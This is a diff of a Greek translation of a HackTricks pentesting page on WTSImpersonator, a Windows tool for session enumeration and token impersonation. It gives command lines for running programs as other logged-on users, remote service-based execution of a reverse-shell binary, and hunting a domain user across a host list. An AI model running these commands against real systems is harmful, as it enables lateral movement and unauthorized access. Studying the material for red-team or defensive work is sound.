@@ -1,51 +1,53 @@
-# WTS Impersonator
+# <span class="translation-source-anchor" id="wts-impersonator"></span>Πλαστοπροσωπία WTS
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Το **WTSImpersonator**, από τον Omri Baso, χρησιμοποιεί τα Windows Terminal Services APIs που εκτίθενται μέσω του RPC named pipe `\\pipe\LSM_API_service` για την απαρίθμηση των συνδεδεμένων sessions και την εκκίνηση μιας διεργασίας με το token ενός επιλεγμένου χρήστη. Υποστηρίζει local enumeration και execution, καθώς και remote workflows που βασίζονται σε service.<sup>[[1]](#references)</sup>
+Το **WTSImpersonator**, από τον Omri Baso, χρησιμοποιεί τα API των Windows Terminal Services που εκτίθενται μέσω του επώνυμου σωλήνα RPC `\\pipe\LSM_API_service`, για να απαριθμήσει τις συνδεδεμένες συνεδρίες και να ξεκινήσει μια διεργασία με το διακριτικό ενός επιλεγμένου χρήστη. Υποστηρίζει τοπική απαρίθμηση και εκτέλεση, καθώς και απομακρυσμένες ροές εργασίας μέσω υπηρεσίας.<sup>[[1]](#references)</sup>
 
-## Βασική λειτουργικότητα
+## <span class="translation-source-anchor" id="core-functionality"></span>Βασική λειτουργικότητα
 
-Το local execution flow του χρησιμοποιεί την ακόλουθη ακολουθία API:<sup>[[1]](#references)[[2]](#references)</sup>
+Η τοπική ροή εκτέλεσής του χρησιμοποιεί την ακόλουθη ακολουθία API:<sup>[[1]](#references)[[2]](#references)</sup>
+
 ```text
 WTSEnumerateSessionsA → WTSQuerySessionInformationA → WTSQueryUserToken → CreateProcessAsUserW
 ```
-## Ενότητες και χρήση
 
-- **Enumerate users:** Το tool μπορεί να απαριθμήσει sessions στον τοπικό ή σε έναν remote host.
+## <span class="translation-source-anchor" id="modules-and-usage"></span>Λειτουργικές μονάδες και χρήση
 
-- Τοπικά:
-```bash
-.\WTSImpersonator.exe -m enum
-```
-- Απομακρυσμένα, καθορίστε μια IP address ή ένα hostname:
-```bash
-.\WTSImpersonator.exe -m enum -s 192.168.40.131
-```
+- **Απαρίθμηση χρηστών:** Το εργαλείο μπορεί να απαριθμήσει συνεδρίες στον τοπικό ή σε απομακρυσμένο υπολογιστή.
 
-- **Execute commands:** Τα modules `exec` και `exec-remote` απαιτούν service context. Η Microsoft τεκμηριώνει ότι το `WTSQueryUserToken` απαιτεί ο caller να εκτελείται ως `LocalSystem` με το privilege `SE_TCB_NAME`.<sup>[[2]](#references)</sup>
+  - Locally:
+    ```bash
+    .\WTSImpersonator.exe -m enum
+    ```
+  - Για απομακρυσμένη χρήση, καθορίστε μια διεύθυνση IP ή ένα όνομα κεντρικού υπολογιστή:
+    ```bash
+    .\WTSImpersonator.exe -m enum -s 192.168.40.131
+    ```
 
-- Τοπική εκτέλεση εντολών:
-```bash
-.\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
-```
-- Το PsExec μπορεί να εκκινήσει ένα command prompt ως `LocalSystem` για testing:
-```bash
-.\PsExec64.exe -accepteula -s cmd.exe
-```
+- **Εκτέλεση εντολών:** Οι λειτουργικές μονάδες `exec` και `exec-remote` χρειάζονται περιβάλλον υπηρεσίας. Η Microsoft αναφέρει ότι η `WTSQueryUserToken` απαιτεί από τον καλούντα να εκτελείται ως `LocalSystem` με το δικαίωμα `SE_TCB_NAME`.<sup>[[2]](#references)</sup>
 
-- **Remote command execution:** Το remote mode δημιουργεί ένα service στο target μέσω workflow παρόμοιου με του PsExec και επομένως απαιτεί δικαιώματα για την εγκατάσταση και την εκκίνησή του.<sup>[[1]](#references)</sup>
+  - Τοπική εκτέλεση εντολών:
+    ```bash
+    .\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
+    ```
+  - Το PsExec μπορεί να εκκινήσει μια γραμμή εντολών `LocalSystem` για δοκιμές:
+    ```bash
+    .\PsExec64.exe -accepteula -s cmd.exe
+    ```
 
-- Παράδειγμα:
-```bash
-.\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
-```
+- **Απομακρυσμένη εκτέλεση εντολών:** Η απομακρυσμένη λειτουργία δημιουργεί μια υπηρεσία στον υπολογιστή-στόχο, με ροή εργασίας παρόμοια με του PsExec, και επομένως απαιτεί δικαιώματα εγκατάστασης και εκκίνησης της υπηρεσίας.<sup>[[1]](#references)</sup>
 
-- **User hunting:** Το module `user-hunter` αναζητά σε μια λίστα hosts το session ενός συγκεκριμένου user και προσπαθεί να εκτελέσει το παρεχόμενο πρόγραμμα σε αυτό το context.<sup>[[1]](#references)</sup>
-- Παράδειγμα χρήσης:
-```bash
-.\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
-```
+  - Example:
+    ```bash
+    .\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
+    ```
+
+- **Εντοπισμός χρηστών:** Η λειτουργική μονάδα `user-hunter` αναζητά σε μια λίστα υπολογιστών τη συνεδρία ενός συγκεκριμένου χρήστη και επιχειρεί να εκτελέσει το παρεχόμενο πρόγραμμα σε αυτό το περιβάλλον.<sup>[[1]](#references)</sup>
+  - Παράδειγμα χρήσης:
+    ```bash
+    .\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
+    ```
 
 ## <span class="translation-source-anchor" id="references"></span>Πηγές
 
